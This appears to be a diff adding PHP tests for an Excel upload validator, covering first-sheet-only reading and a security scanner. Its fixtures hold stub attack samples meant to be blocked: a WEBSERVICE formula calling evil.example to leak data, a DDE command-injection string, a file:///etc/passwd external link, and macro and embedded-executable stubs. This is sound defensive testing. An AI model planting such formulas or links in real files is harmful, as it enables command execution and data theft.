@@ -291,9 +291,94 @@ try {
     $r_trav = DashD_Excel_Validator::validate_file($trav_path);
     dashd_test_assert(!$r_trav['valid'] && ($r_trav['errors'][0]['code'] ?? '') === 'zip_unsafe_path', 'Blocks ZIP path traversal entries');
 
+    // 5b. Multi-sheet first-sheet-only rule: Sheet 1 valid + extra sheets ignored; Sheet 1 missing table fails!
+    $f_multi_ok = dashd_build_fixture_xlsx([
+        'MainSheet' => dashd_fact_sheet_xml(['title' => 'Fact Sheet Total Q2 2026']),
+        'Notes' => '<sheetData><row r="1">' . dashd_inline_cell('A1', 'Internal Notes') . '</row></sheetData>',
+        'OldArchive' => dashd_fact_sheet_xml(['title' => 'Fact Sheet Total Q1 2025']),
+    ], [], ['xl/printerSettings/printerSettings1.bin' => 'benign-printer-settings']);
+    $cleanup_files[] = $f_multi_ok;
+    $r_multi_ok = DashD_Excel_Validator::validate_file($f_multi_ok);
+    dashd_test_assert($r_multi_ok['valid'] === true, 'Multi-sheet workbook with valid Sheet 1 passes validation (benign printerSettings allowed)');
+    dashd_test_assert(($r_multi_ok['meta']['sheet_name'] ?? '') === 'MainSheet' && ($r_multi_ok['meta']['period_label'] ?? '') === 'Q2 2026', 'Reads ONLY first worksheet MainSheet (Q2 2026)');
+    dashd_test_assert(($r_multi_ok['meta']['ignored_sheets'] ?? []) === ['Notes', 'OldArchive'], 'Lists ignored extra sheets accurately');
+    dashd_test_assert(in_array('extra_sheets_ignored', array_column($r_multi_ok['warnings'], 'code'), true), 'Emits extra_sheets_ignored warning for multi-sheet workbook');
+
+    $f_multi_bad = dashd_build_fixture_xlsx([
+        'CoverPage' => '<sheetData><row r="1">' . dashd_inline_cell('A1', 'Cover Page Only') . '</row></sheetData>',
+        'RealData' => dashd_fact_sheet_xml(['title' => 'Fact Sheet Total Q2 2026']),
+    ]);
+    $cleanup_files[] = $f_multi_bad;
+    $r_multi_bad = DashD_Excel_Validator::validate_file($f_multi_bad);
+    dashd_test_assert($r_multi_bad['valid'] === false && ($r_multi_bad['errors'][0]['code'] ?? '') === 'table_not_found_first_sheet', 'Fails when Fact Sheet Total is on Sheet 2 instead of Sheet 1');
+
+    // 5c. Deep Excel security scanner: macros, XLM macrosheets, ActiveX, embedded EXE, external links, DDE/malicious formulas, legacy OLE2 binary.
+    $ole_bin = tempnam(sys_get_temp_dir(), 'dashd_ole_') . '.xlsx';
+    file_put_contents($ole_bin, "\xD0\xCF\x11\xE0\xA1\xB1\x1A\xE1legacy-xls-payload");
+    $cleanup_files[] = $ole_bin;
+    $r_ole = DashD_Excel_Validator::validate_file($ole_bin);
+    dashd_test_assert(!$r_ole['valid'] && ($r_ole['errors'][0]['code'] ?? '') === 'security_legacy_binary' && ($r_ole['errors'][0]['severity'] ?? '') === 'security', 'Blocks legacy OLE2 binary .xls disguised as .xlsx');
+
+    $vba_path = dashd_build_fixture_xlsx(['Sheet1' => dashd_fact_sheet_xml()], [], ['xl/vbaProject.bin' => 'vba-binary']);
+    $cleanup_files[] = $vba_path;
+    $r_vba = DashD_Excel_Validator::validate_file($vba_path);
+    dashd_test_assert(!$r_vba['valid'] && ($r_vba['errors'][0]['code'] ?? '') === 'security_macros_detected' && ($r_vba['errors'][0]['severity'] ?? '') === 'security', 'Blocks hidden xl/vbaProject.bin macros');
+
+    $xlm_path = dashd_build_fixture_xlsx(['Sheet1' => dashd_fact_sheet_xml()], [], ['xl/macrosheets/sheet1.xml' => '<macrosheet/>']);
+    $cleanup_files[] = $xlm_path;
+    $r_xlm = DashD_Excel_Validator::validate_file($xlm_path);
+    dashd_test_assert(!$r_xlm['valid'] && ($r_xlm['errors'][0]['code'] ?? '') === 'security_macros_detected', 'Blocks Excel 4.0 XLM macrosheets');
+
+    $activex_path = dashd_build_fixture_xlsx(['Sheet1' => dashd_fact_sheet_xml()], [], ['xl/activeX/activeX1.xml' => '<ax/>']);
+    $cleanup_files[] = $activex_path;
+    $r_ax = DashD_Excel_Validator::validate_file($activex_path);
+    dashd_test_assert(!$r_ax['valid'] && ($r_ax['errors'][0]['code'] ?? '') === 'security_embedded_objects', 'Blocks ActiveX controls');
+
+    $embed_path = dashd_build_fixture_xlsx(['Sheet1' => dashd_fact_sheet_xml()], [], ['xl/embeddings/dropper.exe' => 'MZ']);
+    $cleanup_files[] = $embed_path;
+    $r_emb = DashD_Excel_Validator::validate_file($embed_path);
+    dashd_test_assert(!$r_emb['valid'] && ($r_emb['errors'][0]['code'] ?? '') === 'security_embedded_objects', 'Blocks embedded executable objects');
+
+    $extlink_path = dashd_build_fixture_xlsx(['Sheet1' => dashd_fact_sheet_xml()], [], ['xl/externalLinks/externalLink1.xml' => '<externalLink/>']);
+    $cleanup_files[] = $extlink_path;
+    $r_ext = DashD_Excel_Validator::validate_file($extlink_path);
+    dashd_test_assert(!$r_ext['valid'] && ($r_ext['errors'][0]['code'] ?? '') === 'security_external_links', 'Blocks external workbook links');
+
+    $extrel_path = dashd_build_fixture_xlsx(['Sheet1' => dashd_fact_sheet_xml()], [], [
+        'xl/worksheets/_rels/sheet1.xml.rels' => '<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId9" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="file:///etc/passwd" TargetMode="External"/></Relationships>',
+    ]);
+    $cleanup_files[] = $extrel_path;
+    $r_extrel = DashD_Excel_Validator::validate_file($extrel_path);
+    dashd_test_assert(!$r_extrel['valid'] && ($r_extrel['errors'][0]['code'] ?? '') === 'security_external_links', 'Blocks external relationship targets in .rels');
+
+    $dde_formula_path = dashd_build_fixture_xlsx([
+        'Sheet1' => dashd_fact_sheet_xml([
+            'cell_overrides' => [
+                'B5' => '<c r="B5"><f>WEBSERVICE("http://evil.example/leak")</f><v>100</v></c>',
+            ],
+        ]),
+    ]);
+    $cleanup_files[] = $dde_formula_path;
+    $r_dde = DashD_Excel_Validator::validate_file($dde_formula_path);
+    dashd_test_assert(!$r_dde['valid'] && ($r_dde['errors'][0]['code'] ?? '') === 'security_dangerous_formula', 'Blocks WEBSERVICE() formula exfiltration');
+
+    $dde_str_path = dashd_build_fixture_xlsx([
+        'Sheet1' => dashd_fact_sheet_xml([
+            'cell_overrides' => [
+                'F5' => dashd_inline_cell('F5', "=CMD|' /C calc'!A0"),
+            ],
+        ]),
+    ]);
+    $cleanup_files[] = $dde_str_path;
+    $r_dde_str = DashD_Excel_Validator::validate_file($dde_str_path);
+    dashd_test_assert(!$r_dde_str['valid'] && ($r_dde_str['errors'][0]['code'] ?? '') === 'security_dangerous_formula', 'Blocks DDE command injection string payload');
+
     // 6. Private upload storage: .htaccess + web.config + index.php + PHP 403 guard wrapper + round-trip.
     $storage_dir = sys_get_temp_dir() . '/dashd_excel_priv_' . bin2hex(random_bytes(6));
     $cleanup_dirs[] = $storage_dir;
+
+    $bad_macro_ext = DashD_Excel_Storage::store_xlsx($f1, 'report.xlsm', 5242880, $storage_dir);
+    dashd_test_assert(empty($bad_macro_ext['ok']) && ($bad_macro_ext['error_code'] ?? '') === 'security_macro_extension', 'Storage explicitly blocks .xlsm macro extension');
 
     $bad_ext = DashD_Excel_Storage::store_xlsx($f1, 'report.csv', 5242880, $storage_dir);
     dashd_test_assert(empty($bad_ext['ok']) && ($bad_ext['error_code'] ?? '') === 'invalid_extension', 'Storage rejects non-.xlsx extension');
